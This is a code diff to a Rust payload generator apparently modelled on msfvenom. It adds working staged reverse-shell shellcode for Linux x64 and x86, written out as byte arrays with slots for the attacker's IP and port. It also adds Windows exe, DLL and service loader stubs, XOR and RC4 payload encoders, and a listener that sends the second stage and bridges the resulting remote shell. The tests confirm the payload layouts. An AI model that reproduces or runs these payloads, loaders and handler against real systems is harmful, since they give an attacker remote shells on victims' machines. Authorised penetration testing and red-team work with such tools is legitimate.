@@ -21,16 +21,75 @@ use std::time::Duration;
 /// Default payload for `redhawk msfvenom` when `-p` is omitted.
 pub const DEFAULT_PAYLOAD: &str = "windows/x64/shell_reverse_tcp";
 
-/// Output formats: three binary containers plus text encodings.
+/// Output formats: binary containers plus text encodings.
 pub const FORMATS: &[&str] = &[
-    "raw", "elf", "exe", "c", "csharp", "python", "bash", "hex", "base64",
+    "raw", "elf", "exe", "exe-service", "dll", "c", "csharp", "python", "bash", "hex",
+    "base64",
 ];
 
 const TPL_ELF_X64: &[u8] = include_bytes!("tpl_elf_x64.bin");
 const TPL_ELF_X86: &[u8] = include_bytes!("tpl_elf_x86.bin");
 const STUB_X64: &[u8] = include_bytes!("stub_x64.exe");
+const STUB_X86: &[u8] = include_bytes!("stub_x86.exe");
+const STUB_DLL_X64: &[u8] = include_bytes!("stub_dll_x64.dll");
+const STUB_DLL_X86: &[u8] = include_bytes!("stub_dll_x86.dll");
+const STUB_SERVICE_X64: &[u8] = include_bytes!("stub_service_x64.exe");
+const STUB_SERVICE_X86: &[u8] = include_bytes!("stub_service_x86.exe");
 const STUB_MARKER: &[u8] = b"RHSC0001MARKER!!";
 const STUB_SLOT: usize = 8192;
+
+/// Linux staged shell payloads: stager bytes are Metasploit 6.5.9 compatible and
+/// the native handler sends the matching stage on connect.
+struct Staged {
+    name: &'static str,
+    template: &'static [u8],
+    host_off: usize,
+    port_off: usize,
+    x64: bool,
+    stage: &'static [u8],
+}
+
+const STAGED: &[Staged] = &[
+    Staged {
+        name: "linux/x64/shell/reverse_tcp",
+        template: b"\x31\xff\x6a\x09\x58\x99\xb6\x10\x48\x89\xd6\x4d\x31\xc9\x6a\x22\x41\x5a\x6a\x07\x5a\x0f\x05\x48\x85\xc0\x78\x51\x6a\x0a\x41\x59\x50\x6a\x29\x58\x99\x6a\x02\x5f\x6a\x01\x5e\x0f\x05\x48\x85\xc0\x78\x3b\x48\x97\x48\xb9\x02\x00\x11\x5c\x01\x02\x03\x04\x51\x48\x89\xe6\x6a\x10\x5a\x6a\x2a\x58\x0f\x05\x59\x48\x85\xc0\x79\x25\x49\xff\xc9\x74\x18\x57\x6a\x23\x58\x6a\x00\x6a\x05\x48\x89\xe7\x48\x31\xf6\x0f\x05\x59\x59\x5f\x48\x85\xc0\x79\xc7\x6a\x3c\x58\x6a\x01\x5f\x0f\x05\x5e\x6a\x26\x5a\x0f\x05\x48\x85\xc0\x78\xed\xff\xe6",
+        host_off: 58,
+        port_off: 56,
+        x64: true,
+        stage: b"\x6a\x03\x5e\x48\xff\xce\x6a\x21\x58\x0f\x05\x75\xf6\x6a\x3b\x58\x99\x48\xbb\x2f\x62\x69\x6e\x2f\x73\x68\x00\x53\x48\x89\xe7\x52\x57\x48\x89\xe6\x0f\x05",
+    },
+    Staged {
+        name: "linux/x86/shell/reverse_tcp",
+        template: b"\x6a\x0a\x5e\x31\xdb\xf7\xe3\x53\x43\x53\x6a\x02\xb0\x66\x89\xe1\xcd\x80\x97\x5b\x68\x01\x02\x03\x04\x68\x02\x00\x11\x5c\x89\xe1\x6a\x66\x58\x50\x51\x57\x89\xe1\x43\xcd\x80\x85\xc0\x79\x19\x4e\x74\x3d\x68\xa2\x00\x00\x00\x58\x6a\x00\x6a\x05\x89\xe3\x31\xc9\xcd\x80\x85\xc0\x79\xbd\xeb\x27\xb2\x07\xb9\x00\x10\x00\x00\x89\xe3\xc1\xeb\x0c\xc1\xe3\x0c\xb0\x7d\xcd\x80\x85\xc0\x78\x10\x5b\x89\xe1\x99\xb2\x24\xb0\x03\xcd\x80\x85\xc0\x78\x02\xff\xe1\xb8\x01\x00\x00\x00\xbb\x01\x00\x00\x00\xcd\x80",
+        host_off: 21,
+        port_off: 28,
+        x64: false,
+        stage: b"\x89\xfb\x6a\x02\x59\x6a\x3f\x58\xcd\x80\x49\x79\xf8\x6a\x0b\x58\x99\x52\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x52\x53\x89\xe1\xcd\x80",
+    },
+];
+
+fn staged(name: &str) -> Option<&'static Staged> {
+    STAGED.iter().find(|s| s.name == name)
+}
+
+pub fn is_staged(name: &str) -> bool {
+    staged(name).is_some()
+}
+
+/// Names of the built-in staged shell payloads.
+pub fn staged_names() -> impl Iterator<Item = &'static str> {
+    STAGED.iter().map(|s| s.name)
+}
+
+/// Stage bytes a handler must send for a staged payload, or `None` for a
+/// single payload. Unknown/unsupported names are rejected.
+pub fn stage_for(name: &str) -> Result<Option<&'static [u8]>> {
+    if let Some(s) = staged(name) {
+        return Ok(Some(s.stage));
+    }
+    check(name)?;
+    Ok(None)
+}
 
 pub enum Output {
     Binary(Vec<u8>),
@@ -54,6 +113,8 @@ pub struct Options {
     pub dll: Option<String>,
     pub scopeid: Option<u32>,
     pub shellpath: Option<String>,
+    /// `xor:<byte>` or `rc4:<passphrase>`; byte transform only, no decoder stub.
+    pub encoder: Option<String>,
 }
 
 /// Catalog listing for CLI help / `msfvenom --list`.
@@ -94,7 +155,7 @@ fn lookup(name: &str) -> Result<&'static Entry> {
 }
 
 pub fn is_supported(name: &str) -> bool {
-    raw_entry(name).is_some_and(|e| e.kind != Kind::Unsupported)
+    staged(name).is_some() || raw_entry(name).is_some_and(|e| e.kind != Kind::Unsupported)
 }
 
 pub fn is_bind(name: &str) -> bool {
@@ -106,6 +167,9 @@ pub fn is_windows(name: &str) -> bool {
 }
 
 pub fn default_format(name: &str) -> &'static str {
+    if staged(name).is_some() {
+        return "elf";
+    }
     raw_entry(name).map_or("raw", |e| e.default_fmt)
 }
 
@@ -190,29 +254,31 @@ fn validate_options(entry: &Entry, o: &Options) -> Result<()> {
 
 /// True when the payload needs LHOST/AHOST supplied (RHost is optional).
 pub fn requires_host(name: &str) -> bool {
-    raw_entry(name).is_some_and(entry_requires_host)
+    staged(name).is_some() || raw_entry(name).is_some_and(entry_requires_host)
 }
 
 /// True when the payload needs a port supplied (CPORT-only payloads with a
 /// built-in default do not).
 pub fn requires_port(name: &str) -> bool {
-    raw_entry(name).is_some_and(entry_requires_port)
+    staged(name).is_some() || raw_entry(name).is_some_and(entry_requires_port)
 }
 
 /// True when the payload reads any host field (-l/--rhost/--ahost accepted).
 pub fn accepts_host(name: &str) -> bool {
-    raw_entry(name).is_some_and(entry_has_host_field)
+    staged(name).is_some() || raw_entry(name).is_some_and(entry_has_host_field)
 }
 
 /// True when the payload reads LPORT or CPORT (-P/--cport accepted).
 pub fn accepts_port(name: &str) -> bool {
-    raw_entry(name).is_some_and(|e| {
-        e.kind == Kind::Builtin || uses_lport(e) || uses_cport(e)
-    })
+    staged(name).is_some()
+        || raw_entry(name).is_some_and(|e| e.kind == Kind::Builtin || uses_lport(e) || uses_cport(e))
 }
 
 /// Verify the payload exists and is supported before target parsing.
 pub fn check(name: &str) -> Result<()> {
+    if staged(name).is_some() {
+        return Ok(());
+    }
     lookup(name).map(|_| ())
 }
 
@@ -393,7 +459,11 @@ fn resolve_text(entry: &Entry, o: &Options) -> Result<Vec<u8>> {
                         .or_else(|| o.rhost.clone())
                         .unwrap_or_else(|| o.lhost.clone()),
                     b"LPORT" => o.lport.to_string(),
-                    b"CPORT" => o.cport.unwrap_or(o.lport).to_string(),
+                    b"CPORT" => o
+                        .cport
+                        .or(if o.lport != 0 { Some(o.lport) } else { None })
+                        .unwrap_or(entry.cport_default)
+                        .to_string(),
                     b"CMD" => o
                         .cmd
                         .clone()
@@ -487,20 +557,36 @@ pub fn shellcode(name: &str, lhost: &str, lport: u16) -> Result<Vec<u8>> {
 
 /// Raw shellcode with explicit payload options.
 pub fn shellcode_with(name: &str, opts: &Options) -> Result<Vec<u8>> {
+    if let Some(s) = staged(name) {
+        return resolve_staged(s, opts);
+    }
     let entry = lookup(name)?;
     resolve_shellcode(entry, opts)
 }
 
+fn resolve_staged(s: &Staged, o: &Options) -> Result<Vec<u8>> {
+    if o.rhost.is_some() || o.ahost.is_some() || o.cport.is_some() || o.cmd.is_some()
+        || o.exitfunc.is_some() || o.tag.is_some() || o.shell.is_some() || o.argv0.is_some()
+        || o.dll.is_some() || o.scopeid.is_some() || o.shellpath.is_some()
+    {
+        bail!("{} only reads -l <lhost> and -P <lport>", s.name);
+    }
+    if o.lport == 0 {
+        bail!("lport must be 1-65535");
+    }
+    let ip: Ipv4Addr = o
+        .lhost
+        .trim()
+        .parse()
+        .map_err(|_| anyhow!("lhost must be an IPv4 address for {}, got {:?}", s.name, o.lhost))?;
+    let mut out = s.template.to_vec();
+    out[s.port_off..s.port_off + 2].copy_from_slice(&o.lport.to_be_bytes());
+    out[s.host_off..s.host_off + 4].copy_from_slice(&ip.octets());
+    Ok(out)
+}
+
 /// Wrap shellcode in an ELF executable using upstream's loader templates.
-fn wrap_elf(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
-    let x64 = match entry.elf_tpl {
-        ElfTpl::X64 => true,
-        ElfTpl::X86 => false,
-        ElfTpl::None => bail!(
-            "elf output requires a linux/x64 or linux/x86 payload, got {}",
-            entry.name
-        ),
-    };
+fn wrap_elf_parts(sc: &[u8], x64: bool) -> Result<Vec<u8>> {
     let tpl = if x64 { TPL_ELF_X64 } else { TPL_ELF_X86 };
     let total = tpl.len() + sc.len();
     let mut out = tpl.to_vec();
@@ -518,25 +604,74 @@ fn wrap_elf(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
     Ok(out)
 }
 
-/// Wrap x64 Windows shellcode in the embedded loader stub: overwrite the
-/// 8 KiB NOP slot (prefixed by STUB_MARKER) in place.
-fn wrap_exe(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
-    if !entry.name.starts_with("windows/x64/") {
-        bail!(
-            "exe output supports windows/x64 payloads only, got {}; use raw or c for other payloads",
+fn wrap_elf(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
+    let x64 = match entry.elf_tpl {
+        ElfTpl::X64 => true,
+        ElfTpl::X86 => false,
+        ElfTpl::None => bail!(
+            "elf output requires a linux/x64 or linux/x86 payload, got {}",
             entry.name
-        );
-    }
+        ),
+    };
+    wrap_elf_parts(sc, x64)
+}
+
+/// Stamp shellcode into an embedded PE loader stub. The marker occurs at the
+/// start of the 8 KiB slot; any duplicate marker left in padding is zeroed.
+fn stamp_stub(stub: &[u8], sc: &[u8], what: &str) -> Result<Vec<u8>> {
     if sc.len() > STUB_SLOT {
-        bail!("payload too large for exe stub ({} > {STUB_SLOT})", sc.len());
+        bail!("payload too large for {what} stub ({} > {STUB_SLOT})", sc.len());
     }
-    let mut out = STUB_X64.to_vec();
+    let mut out = stub.to_vec();
     let pos = out
         .windows(STUB_MARKER.len())
         .position(|w| w == STUB_MARKER)
-        .context("exe stub marker missing")?;
+        .with_context(|| format!("{what} stub marker missing"))?;
     out[pos..pos + sc.len()].copy_from_slice(sc);
+    let mut from = pos + STUB_MARKER.len();
+    while let Some(rel) = out[from..].windows(STUB_MARKER.len()).position(|w| w == STUB_MARKER) {
+        let at = from + rel;
+        for b in &mut out[at..at + STUB_MARKER.len()] {
+            *b = 0;
+        }
+        from = at + STUB_MARKER.len();
+    }
     Ok(out)
+}
+
+fn windows_bits(entry: &Entry) -> Result<bool> {
+    let x64 = entry.name.starts_with("windows/x64/");
+    let x86 = entry.name.starts_with("windows/") && !x64;
+    if !x64 && !x86 {
+        bail!(
+            "PE output supports windows/x64 and windows (x86) payloads only, got {}; use raw or c for other payloads",
+            entry.name
+        );
+    }
+    Ok(x64)
+}
+
+fn wrap_exe(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
+    let stub = if windows_bits(entry)? { STUB_X64 } else { STUB_X86 };
+    stamp_stub(stub, sc, "exe")
+}
+
+fn wrap_service(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
+    let stub = if windows_bits(entry)? {
+        STUB_SERVICE_X64
+    } else {
+        STUB_SERVICE_X86
+    };
+    stamp_stub(stub, sc, "exe-service")
+}
+
+fn wrap_dll(sc: &[u8], entry: &Entry) -> Result<Vec<u8>> {
+    let stub = if windows_bits(entry)? {
+        STUB_DLL_X64
+    } else {
+        STUB_DLL_X86
+    };
+    stamp_stub(stub, sc, "dll")
 }
 
 fn hex(sc: &[u8]) -> String {
@@ -589,20 +724,96 @@ pub fn build(name: &str, lhost: &str, lport: u16, format: Option<&str>) -> Resul
     )
 }
 
+fn parse_xor_key(spec: &str) -> Result<u8> {
+    let value = if let Some(hex) = spec.strip_prefix("0x").or_else(|| spec.strip_prefix("0X")) {
+        u8::from_str_radix(hex, 16)
+    } else {
+        spec.parse::<u8>()
+    };
+    value.map_err(|_| anyhow!("xor key must be 0-255 or 0x00-0xff, got {spec:?}"))
+}
+
+fn rc4(key: &[u8], data: &[u8]) -> Vec<u8> {
+    let mut s = [0u8; 256];
+    for (i, b) in s.iter_mut().enumerate() {
+        *b = i as u8;
+    }
+    let mut j = 0u8;
+    for i in 0..256 {
+        j = j.wrapping_add(s[i]).wrapping_add(key[i % key.len()]);
+        s.swap(i, j as usize);
+    }
+    let (mut i, mut j) = (0u8, 0u8);
+    data.iter()
+        .map(|b| {
+            i = i.wrapping_add(1);
+            j = j.wrapping_add(s[i as usize]);
+            s.swap(i as usize, j as usize);
+            b ^ s[s[i as usize].wrapping_add(s[j as usize]) as usize]
+        })
+        .collect()
+}
+
+/// Byte transform only: no decoder stub is prepended, and this is not an AV
+/// evasion feature. Use it for custom loaders.
+fn apply_encoder(sc: &[u8], spec: &str) -> Result<Vec<u8>> {
+    let (kind, key) = spec
+        .split_once(':')
+        .ok_or_else(|| anyhow!("encoder must be xor:<byte> or rc4:<passphrase>, got {spec:?}"))?;
+    match kind.to_ascii_lowercase().as_str() {
+        "xor" => {
+            let k = parse_xor_key(key)?;
+            Ok(sc.iter().map(|b| b ^ k).collect())
+        }
+        "rc4" => {
+            if key.is_empty() {
+                bail!("rc4 encoder needs a non-empty passphrase");
+            }
+            Ok(rc4(key.as_bytes(), sc))
+        }
+        other => bail!("unknown encoder {other:?}; supported: xor:<byte>, rc4:<passphrase>"),
+    }
+}
+
 /// Build the payload with explicit options.
 pub fn build_with(name: &str, opts: &Options, format: Option<&str>) -> Result<Output> {
-    let entry = lookup(name)?;
     let format = format
-        .unwrap_or(entry.default_fmt)
+        .unwrap_or_else(|| default_format(name))
         .to_ascii_lowercase();
     if !FORMATS.contains(&format.as_str()) {
         bail!("unknown format: {format}\nformats: {}", FORMATS.join(", "));
     }
-    let sc = resolve_shellcode(entry, opts)?;
+    let binary_container = matches!(format.as_str(), "elf" | "exe" | "exe-service" | "dll");
+    if opts.encoder.is_some() && binary_container {
+        bail!(
+            "encoders apply to raw and text formats only; {format} containers need plain shellcode \
+             (encode raw output for a custom loader)"
+        );
+    }
+    let (sc, staged_x64) = if let Some(s) = staged(name) {
+        (resolve_staged(s, opts)?, Some(s.x64))
+    } else {
+        (resolve_shellcode(lookup(name)?, opts)?, None)
+    };
+    let sc = match &opts.encoder {
+        Some(spec) => apply_encoder(&sc, spec)?,
+        None => sc,
+    };
+    let pe = |f: fn(&[u8], &Entry) -> Result<Vec<u8>>| -> Result<Vec<u8>> {
+        if staged_x64.is_some() {
+            bail!("PE output supports Windows payloads only, got {name}");
+        }
+        f(&sc, lookup(name)?)
+    };
     Ok(match format.as_str() {
         "raw" => Output::Binary(sc),
-        "elf" => Output::Binary(wrap_elf(&sc, entry)?),
-        "exe" => Output::Binary(wrap_exe(&sc, entry)?),
+        "elf" => match staged_x64 {
+            Some(x64) => Output::Binary(wrap_elf_parts(&sc, x64)?),
+            None => Output::Binary(wrap_elf(&sc, lookup(name)?)?),
+        },
+        "exe" => Output::Binary(pe(wrap_exe)?),
+        "exe-service" => Output::Binary(pe(wrap_service)?),
+        "dll" => Output::Binary(pe(wrap_dll)?),
         other => Output::Text(text_format(&sc, other)?),
     })
 }
@@ -612,6 +823,12 @@ pub fn build_with(name: &str, opts: &Options, format: Option<&str>) -> Result<Ou
 /// accept sessions and bridge each socket to stdin/stdout. Blocking; Ctrl+C
 /// stops it. Stdin EOF ends the handler after the current session closes.
 pub fn run_handler(lhost: &str, lport: u16) -> Result<()> {
+    run_handler_stage(lhost, lport, None)
+}
+
+/// Like [`run_handler`], sending `stage` to each connection before bridging.
+/// Needed for staged shell payloads (e.g. `linux/x64/shell/reverse_tcp`).
+pub fn run_handler_stage(lhost: &str, lport: u16, stage: Option<&[u8]>) -> Result<()> {
     use std::sync::atomic::{AtomicBool, Ordering};
     use std::sync::{Arc, Mutex};
 
@@ -659,14 +876,26 @@ pub fn run_handler(lhost: &str, lport: u16) -> Result<()> {
     }
 
     let mut n = 0usize;
-    for stream in listener.incoming() {
-        let stream = match stream {
-            Ok(s) => s,
+    listener.set_nonblocking(true)?;
+    loop {
+        if stdin_eof.load(Ordering::Relaxed) && current.lock().map(|c| c.is_none()).unwrap_or(true) {
+            break;
+        }
+        let mut stream = match listener.accept() {
+            Ok((s, _)) => s,
+            Err(e) if e.kind() == io::ErrorKind::WouldBlock => {
+                std::thread::sleep(Duration::from_millis(25));
+                continue;
+            }
             Err(e) => {
                 eprintln!("[!] accept failed: {e}");
                 continue;
             }
         };
+        if let Err(e) = stream.set_nonblocking(false) {
+            eprintln!("[!] session setup failed: {e}");
+            continue;
+        }
         n += 1;
         let peer = stream
             .peer_addr()
@@ -674,18 +903,28 @@ pub fn run_handler(lhost: &str, lport: u16) -> Result<()> {
             .unwrap_or_else(|_| "?".into());
         println!("[*] session {n} opened from {peer}");
         let _ = stream.set_write_timeout(Some(Duration::from_secs(5)));
-        *current.lock().unwrap() = Some(stream.try_clone()?);
-        pump(stream)?;
+        if let Some(stage) = stage {
+            if let Err(e) = stream.write_all(stage).and_then(|_| stream.flush()) {
+                eprintln!("[!] session {n}: sending stage failed: {e}");
+                continue;
+            }
+            println!("[*] session {n}: sent {} byte stage", stage.len());
+        }
+        match stream.try_clone() {
+            Ok(cloned) => *current.lock().unwrap() = Some(cloned),
+            Err(e) => {
+                eprintln!("[!] session {n}: {e}");
+                continue;
+            }
+        }
+        pump(stream);
         *current.lock().unwrap() = None;
         println!("[*] session {n} closed");
-        if stdin_eof.load(Ordering::Relaxed) {
-            break;
-        }
     }
     Ok(())
 }
 
-fn pump(mut stream: TcpStream) -> Result<()> {
+fn pump(mut stream: TcpStream) {
     let _ = stream.set_read_timeout(Some(Duration::from_millis(200)));
     let mut stdout = io::stdout();
     let mut buf = [0u8; 8192];
@@ -693,8 +932,9 @@ fn pump(mut stream: TcpStream) -> Result<()> {
         match stream.read(&mut buf) {
             Ok(0) => break,
             Ok(k) => {
-                stdout.write_all(&buf[..k])?;
-                stdout.flush()?;
+                if stdout.write_all(&buf[..k]).and_then(|_| stdout.flush()).is_err() {
+                    break;
+                }
             }
             Err(e)
                 if e.kind() == io::ErrorKind::WouldBlock
@@ -703,7 +943,6 @@ fn pump(mut stream: TcpStream) -> Result<()> {
         }
     }
     let _ = stream.shutdown(Shutdown::Both);
-    Ok(())
 }
 
 #[cfg(test)]
@@ -1040,8 +1279,176 @@ mod tests {
         assert!(build("linux/x64/shell_reverse_tcp", "example.com", 4444, None).is_err());
         assert!(build("linux/x64/shell_reverse_tcp", "127.0.0.1", 0, None).is_err());
         assert!(build("linux/x64/shell_reverse_tcp", "127.0.0.1", 4444, Some("nope")).is_err());
-        assert!(build("windows/shell_reverse_tcp", "127.0.0.1", 4444, Some("exe")).is_err());
+        assert!(build("windows/shell_reverse_tcp", "127.0.0.1", 4444, Some("exe")).is_ok());
         assert!(build("windows/x64/shell_reverse_tcp", "127.0.0.1", 4444, Some("elf")).is_err());
         assert!(build("linux/armle/shell_reverse_tcp", "127.0.0.1", 4444, Some("elf")).is_err());
+    }
+
+    fn pe_machine(bytes: &[u8]) -> u16 {
+        let pe = u32::from_le_bytes(bytes[0x3c..0x40].try_into().unwrap()) as usize;
+        u16::from_le_bytes(bytes[pe + 4..pe + 6].try_into().unwrap())
+    }
+
+    fn pe_dll(bytes: &[u8]) -> bool {
+        let pe = u32::from_le_bytes(bytes[0x3c..0x40].try_into().unwrap()) as usize;
+        let ch = u16::from_le_bytes(bytes[pe + 22..pe + 24].try_into().unwrap());
+        ch & 0x2000 != 0
+    }
+
+    #[test]
+    fn windows_pe_formats_cover_x86_and_x64() {
+        for (payload, machine, stub) in [
+            ("windows/x64/shell_reverse_tcp", 0x8664u16, STUB_X64.len()),
+            ("windows/shell_reverse_tcp", 0x014c, STUB_X86.len()),
+        ] {
+            let sc = shellcode(payload, "10.0.0.5", 4444).unwrap();
+            let exe = match build(payload, "10.0.0.5", 4444, Some("exe")).unwrap() {
+                Output::Binary(b) => b,
+                _ => panic!("binary expected"),
+            };
+            assert_eq!(&exe[..2], b"MZ");
+            assert_eq!(pe_machine(&exe), machine, "{payload}");
+            assert_eq!(exe.len(), stub);
+            assert!(exe.windows(sc.len()).any(|w| w == sc.as_slice()));
+            assert!(!exe.windows(STUB_MARKER.len()).any(|w| w == STUB_MARKER));
+
+            let dll = match build(payload, "10.0.0.5", 4444, Some("dll")).unwrap() {
+                Output::Binary(b) => b,
+                _ => panic!("binary expected"),
+            };
+            assert_eq!(pe_machine(&dll), machine, "{payload} dll");
+            assert!(pe_dll(&dll), "{payload} dll flag");
+            assert!(dll.windows(sc.len()).any(|w| w == sc.as_slice()));
+            assert!(!dll.windows(STUB_MARKER.len()).any(|w| w == STUB_MARKER));
+
+            let svc = match build(payload, "10.0.0.5", 4444, Some("exe-service")).unwrap() {
+                Output::Binary(b) => b,
+                _ => panic!("binary expected"),
+            };
+            assert_eq!(pe_machine(&svc), machine, "{payload} service");
+            assert!(!pe_dll(&svc));
+            assert!(svc.windows(sc.len()).any(|w| w == sc.as_slice()));
+            assert!(!svc.windows(STUB_MARKER.len()).any(|w| w == STUB_MARKER));
+            assert!(svc.windows(14).any(|w| w == b"RedHawkService"));
+        }
+        assert!(build("linux/x64/shell_reverse_tcp", "127.0.0.1", 4444, Some("dll")).is_err());
+        assert!(build("linux/x64/shell_reverse_tcp", "127.0.0.1", 4444, Some("exe-service")).is_err());
+    }
+
+    #[test]
+    fn staged_linux_shell_stagers_match_metasploit_layout() {
+        let x64 = shellcode("linux/x64/shell/reverse_tcp", "1.2.3.4", 4444).unwrap();
+        assert_eq!(x64.len(), 130);
+        assert_eq!(&x64[56..58], &4444u16.to_be_bytes());
+        assert_eq!(&x64[58..62], &[1, 2, 3, 4]);
+        let x86 = shellcode("linux/x86/shell/reverse_tcp", "5.6.7.8", 5555).unwrap();
+        assert_eq!(x86.len(), 123);
+        assert_eq!(&x86[28..30], &5555u16.to_be_bytes());
+        assert_eq!(&x86[21..25], &[5, 6, 7, 8]);
+        assert!(is_supported("linux/x64/shell/reverse_tcp"));
+        assert!(requires_host("linux/x64/shell/reverse_tcp"));
+        assert!(requires_port("linux/x64/shell/reverse_tcp"));
+        assert_eq!(default_format("linux/x64/shell/reverse_tcp"), "elf");
+        assert_eq!(stage_for("linux/x64/shell/reverse_tcp").unwrap().unwrap().len(), 38);
+        assert_eq!(stage_for("linux/x86/shell/reverse_tcp").unwrap().unwrap().len(), 36);
+        assert!(stage_for("linux/x64/shell_reverse_tcp").unwrap().is_none());
+        assert!(stage_for("nope").is_err());
+        let elf = match build("linux/x64/shell/reverse_tcp", "1.2.3.4", 4444, Some("elf")).unwrap() {
+            Output::Binary(b) => b,
+            _ => panic!("binary expected"),
+        };
+        assert_eq!(&elf[..4], b"\x7fELF");
+        assert_eq!(elf.len(), TPL_ELF_X64.len() + 130);
+        assert!(build("linux/x64/shell/reverse_tcp", "1.2.3.4", 4444, Some("exe")).is_err());
+        let bad = build_with(
+            "linux/x64/shell/reverse_tcp",
+            &Options {
+                lhost: "1.2.3.4".into(),
+                lport: 4444,
+                cmd: Some("id".into()),
+                ..Options::default()
+            },
+            Some("raw"),
+        );
+        assert!(bad.is_err());
+    }
+
+    #[test]
+    fn encoders_transform_raw_and_text_only() {
+        let plain = shellcode("linux/x64/shell_reverse_tcp", "1.2.3.4", 4444).unwrap();
+        let xor = |key: &str| -> Vec<u8> {
+            match build_with(
+                "linux/x64/shell_reverse_tcp",
+                &Options {
+                    lhost: "1.2.3.4".into(),
+                    lport: 4444,
+                    encoder: Some(key.into()),
+                    ..Options::default()
+                },
+                Some("raw"),
+            )
+            .unwrap()
+            {
+                Output::Binary(b) => b,
+                _ => panic!("binary expected"),
+            }
+        };
+        let x = xor("xor:0x41");
+        assert_eq!(x.len(), plain.len());
+        assert_eq!(x[0], plain[0] ^ 0x41);
+        assert_ne!(x, plain);
+
+        // RC4 known-answer vector: key "Key", plaintext "Plaintext".
+        assert_eq!(
+            rc4(b"Key", b"Plaintext"),
+            vec![0xbb, 0xf3, 0x16, 0xe8, 0xd9, 0x40, 0xaf, 0x0a, 0xd3]
+        );
+        let text = match build_with(
+            "linux/x64/shell_reverse_tcp",
+            &Options {
+                lhost: "1.2.3.4".into(),
+                lport: 4444,
+                encoder: Some("rc4:secret".into()),
+                ..Options::default()
+            },
+            Some("hex"),
+        )
+        .unwrap()
+        {
+            Output::Text(t) => t,
+            _ => panic!("text expected"),
+        };
+        assert_eq!(text.len(), plain.len() * 2);
+        for bad in ["xor:256", "xor:zz", "rc4:", "bogus:1", "xor"] {
+            let res = build_with(
+                "linux/x64/shell_reverse_tcp",
+                &Options {
+                    lhost: "1.2.3.4".into(),
+                    lport: 4444,
+                    encoder: Some(bad.into()),
+                    ..Options::default()
+                },
+                Some("raw"),
+            );
+            assert!(res.is_err(), "{bad}");
+        }
+        for fmt in ["elf", "exe", "dll", "exe-service"] {
+            let payload = if fmt == "elf" {
+                "linux/x64/shell_reverse_tcp"
+            } else {
+                "windows/x64/shell_reverse_tcp"
+            };
+            let res = build_with(
+                payload,
+                &Options {
+                    lhost: "1.2.3.4".into(),
+                    lport: 4444,
+                    encoder: Some("xor:1".into()),
+                    ..Options::default()
+                },
+                Some(fmt),
+            );
+            assert!(res.is_err(), "{fmt}");
+        }
     }
 }
